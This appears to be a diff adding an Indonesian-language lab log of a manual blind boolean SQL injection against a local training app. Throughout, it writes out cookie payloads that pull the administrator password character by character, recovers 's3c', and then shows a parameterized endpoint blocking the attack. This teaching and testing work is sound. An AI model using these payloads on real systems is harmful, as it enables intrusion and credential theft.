@@ -1,0 +1,77 @@
+========================================================================
+REPEATER (pengganti Burp) — Blind SQLi conditional responses
+Target HANYA http://127.0.0.1:8767/blind-bool (lab-03/app_r3.py)
+Oracle: ada/tidaknya teks 'Welcome back' (status selalu 200).
+Semua payload MANUAL — tanpa Intruder, tanpa sqlmap.
+========================================================================
+
+--- BASELINE ---
+GET /blind-bool   [Cookie: TrackingId=abc123]
+-> 200 | panjang respons: 482 karakter | 'Welcome back': MUNCUL
+   (nilai TrackingId asli (dikenali aplikasi))
+
+--- #1 kontrol BENAR ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND '1'='1'-- ]
+-> 200 | panjang respons: 482 karakter | 'Welcome back': MUNCUL
+   (kondisi yang pasti benar -> 'Welcome back' HARUS muncul)
+
+--- #2 kontrol SALAH ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND '1'='2'-- ]
+-> 200 | panjang respons: 488 karakter | 'Welcome back': HILANG
+   (kondisi yang pasti salah -> 'Welcome back' HARUS hilang)
+
+--- #3 pos1 = 's' ? ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND (SELECT substr(password,1,1) FROM users WHERE username='administrator')='s'-- ]
+-> 200 | panjang respons: 482 karakter | 'Welcome back': MUNCUL
+   (tebakan karakter ke-1 password admin = 's')
+
+--- #4 pos1 = 'a' ? ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND (SELECT substr(password,1,1) FROM users WHERE username='administrator')='a'-- ]
+-> 200 | panjang respons: 488 karakter | 'Welcome back': HILANG
+   (tebakan SALAH karakter ke-1 (kontrol negatif per posisi))
+
+--- #5 pos2 = '3' ? ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND (SELECT substr(password,2,1) FROM users WHERE username='administrator')='3'-- ]
+-> 200 | panjang respons: 482 karakter | 'Welcome back': MUNCUL
+   (tebakan karakter ke-2 password admin = '3')
+
+--- #6 pos2 = 'a' ? ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND (SELECT substr(password,2,1) FROM users WHERE username='administrator')='a'-- ]
+-> 200 | panjang respons: 488 karakter | 'Welcome back': HILANG
+   (tebakan SALAH karakter ke-2 (kontrol negatif per posisi))
+
+--- #7 pos3 = 'c' ? ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND (SELECT substr(password,3,1) FROM users WHERE username='administrator')='c'-- ]
+-> 200 | panjang respons: 482 karakter | 'Welcome back': MUNCUL
+   (tebakan karakter ke-3 password admin = 'c')
+
+--- #8 pos3 = 'a' ? ---
+GET /blind-bool   [Cookie: TrackingId=abc123' AND (SELECT substr(password,3,1) FROM users WHERE username='administrator')='a'-- ]
+-> 200 | panjang respons: 488 karakter | 'Welcome back': HILANG
+   (tebakan SALAH karakter ke-3 (kontrol negatif per posisi))
+
+------------------------------------------------------------------------
+TABEL PERBANDINGAN (9 percobaan: baseline + 2 kontrol + 6 tebakan)
+Percobaan          Status  Panjang (kar.) 'Welcome back'
+BASELINE           200     482      MUNCUL
+#1 kontrol BENAR   200     482      MUNCUL
+#2 kontrol SALAH   200     488      HILANG
+#3 pos1 = 's' ?    200     482      MUNCUL
+#4 pos1 = 'a' ?    200     488      HILANG
+#5 pos2 = '3' ?    200     482      MUNCUL
+#6 pos2 = 'a' ?    200     488      HILANG
+#7 pos3 = 'c' ?    200     482      MUNCUL
+#8 pos3 = 'a' ?    200     488      HILANG
+
+KESIMPULAN:
+  Oracle TERBUKTI: baseline MUNCUL, 1=1 MUNCUL, 1=2 HILANG.
+  3 karakter pertama password administrator: 's3c'
+  (s3c — cocok dengan s3cure-admin-99 yang terbukti lewat UNION
+   di Lesson 3 Ronde 1 dan blind boolean q-mode di Ronde 3.)
+
+--- PEMBANDING AMAN: /blind-bool-aman, payload #1 (1=1) ---
+GET /blind-bool-aman   [Cookie: TrackingId=abc123' AND '1'='1'-- ]
+-> 200 | panjang respons: 488 karakter | 'Welcome back': HILANG
+=> PERBAIKAN TERBUKTI: query berparameter membuat payload kondisional
+   menjadi string biasa — tidak ada oracle, tidak ada ekstraksi.
+========================================================================
